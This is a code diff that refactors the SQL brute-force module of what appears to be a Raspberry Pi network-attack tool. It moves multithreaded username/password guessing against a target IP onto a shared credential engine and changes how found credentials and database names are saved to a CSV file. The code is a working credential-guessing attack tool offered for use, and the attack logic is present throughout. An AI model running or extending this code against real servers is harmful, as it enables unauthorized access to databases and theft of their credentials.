@@ -9,6 +9,7 @@ from queue import Queue
 from shared import SharedData
 from logger import Logger
 from actions.connector_utils import CredentialChecker
+from actions.credential_engine import load_active_wordlists, run_credential_attempts
 
 # Configure the logger
 logger = Logger(name="sql_bruteforce.py", level=logging.DEBUG)
@@ -78,15 +79,15 @@ class SQLConnector:
         # time; we don't build it here so pandas stays off the startup path (the
         # connector is instantiated at boot, saves ~44 MB RSS; measured 111MB->67MB startup on this box).
         self.scan = None
-        self.users = open(shared_data.usersfile, "r").read().splitlines()
-        self.passwords = open(shared_data.passwordsfile, "r").read().splitlines()
+        self.users, self.passwords = load_active_wordlists(shared_data)
 
-        self.lock = threading.Lock()
+        self.lock = threading.RLock()
         self.sqlfile = shared_data.sqlfile
         if not os.path.exists(self.sqlfile):
             with open(self.sqlfile, "w") as f:
                 f.write("IP Address,User,Password,Port,Database\n")
         self.results = []
+        self._pending_results = []
         self.queue = Queue()
         self.console = Console()
 
@@ -137,81 +138,58 @@ class SQLConnector:
             return False, []
 
 
-    def worker(self, progress, task_id, success_flag):
-        """
-        Worker thread to process items in the queue.
-        """
-        while not self.queue.empty():
-            if self.shared_data.orchestrator_should_exit:
-                logger.info("Orchestrator exit signal received, stopping worker thread.")
-                break
-
-            adresse_ip, user, password, port = self.queue.get()
-            success, databases = self.sql_connect(adresse_ip, user, password)
-            
-            if success:
-                with self.lock:
-                    # Ajouter une entrée pour chaque base de données trouvée
-                    for db in databases:
-                        self.results.append([adresse_ip, user, password, port, db])
-                    
-                    logger.success(f"Found credentials for IP: {adresse_ip} | User: {user} | Password: {password}")
-                    logger.success(f"Databases found: {', '.join(databases)}")
-                    self.save_results()
-                    self.remove_duplicates()
-                    success_flag[0] = True
-                    
-            self.queue.task_done()
-            progress.update(task_id, advance=1)
-
     def run_bruteforce(self, adresse_ip, port):
         self.load_scan_file()
 
-        total_tasks = len(self.users) * len(self.passwords)
-        
-        for user in self.users:
-            for password in self.passwords:
-                if self.shared_data.orchestrator_should_exit:
-                    logger.info("Orchestrator exit signal received, stopping bruteforce task addition.")
-                    return False, []
-                self.queue.put((adresse_ip, user, password, port))
+        self.results = []
+        self._pending_results = []
+        self.users, self.passwords = load_active_wordlists(self.shared_data)
 
-        success_flag = [False]
-        threads = []
+        def attempt(user, password):
+            ok, databases = self.sql_connect(adresse_ip, user, password)
+            return ok, databases
 
-        with Progress(SpinnerColumn(), TextColumn("[progress.description]{task.description}"), BarColumn(), TextColumn("[progress.percentage]{task.percentage:>3.0f}%")) as progress:
-            task_id = progress.add_task("[cyan]Bruteforcing SQL...", total=total_tasks)
+        def on_success(user, password, databases):
+            with self.lock:
+                for db in databases:
+                    entry = [adresse_ip, user, password, port, db]
+                    self.results.append(entry)
+                    self._pending_results.append(entry)
+                logger.success(f"Found credentials for IP: {adresse_ip} | User: {user} | Password: {password}")
+                if databases:
+                    logger.success(f"Databases found: {', '.join(databases)}")
+                self.save_results()
+                self.remove_duplicates()
 
-            for _ in range(40):  # Adjust the number of threads based on the RPi Zero's capabilities
-                t = threading.Thread(target=self.worker, args=(progress, task_id, success_flag))
-                t.start()
-                threads.append(t)
-
-            while not self.queue.empty():
-                if self.shared_data.orchestrator_should_exit:
-                    logger.info("Orchestrator exit signal received, stopping bruteforce.")
-                    while not self.queue.empty():
-                        self.queue.get()
-                        self.queue.task_done()
-                    break
-
-            self.queue.join()
-
-            for t in threads:
-                t.join()
-
-        logger.info(f"Bruteforcing complete with success status: {success_flag[0]}")
-        return success_flag[0], self.results  # Return True and the list of successes if at least one attempt was successful
+        result = run_credential_attempts(
+            self.shared_data,
+            "sql",
+            adresse_ip,
+            self.users,
+            self.passwords,
+            attempt,
+            on_success=on_success,
+            stop_on_first_success=False,
+            log=logger,
+        )
+        with self.lock:
+            self.save_results()
+            self.remove_duplicates()
+            results = list(self.results)
+        logger.info(f"Bruteforcing complete with success status: {bool(result.get('success'))}")
+        return bool(result.get("success")), results  # Return True and the list of successes if at least one attempt was successful
 
     def save_results(self):
         """
         Save the results of successful connection attempts to a CSV file.
         """
         import pandas as pd  # lazy: keeps ~44MB pandas out of RAM until an attack action runs
-        df = pd.DataFrame(self.results, columns=['IP Address', 'User', 'Password', 'Port', 'Database'])
+        if not self._pending_results:
+            return
+        df = pd.DataFrame(self._pending_results, columns=['IP Address', 'User', 'Password', 'Port', 'Database'])
         df.to_csv(self.sqlfile, index=False, mode='a', header=not os.path.exists(self.sqlfile))
         logger.info(f"Saved results to {self.sqlfile}")
-        self.results = []
+        self._pending_results.clear()
 
     def remove_duplicates(self):
         """
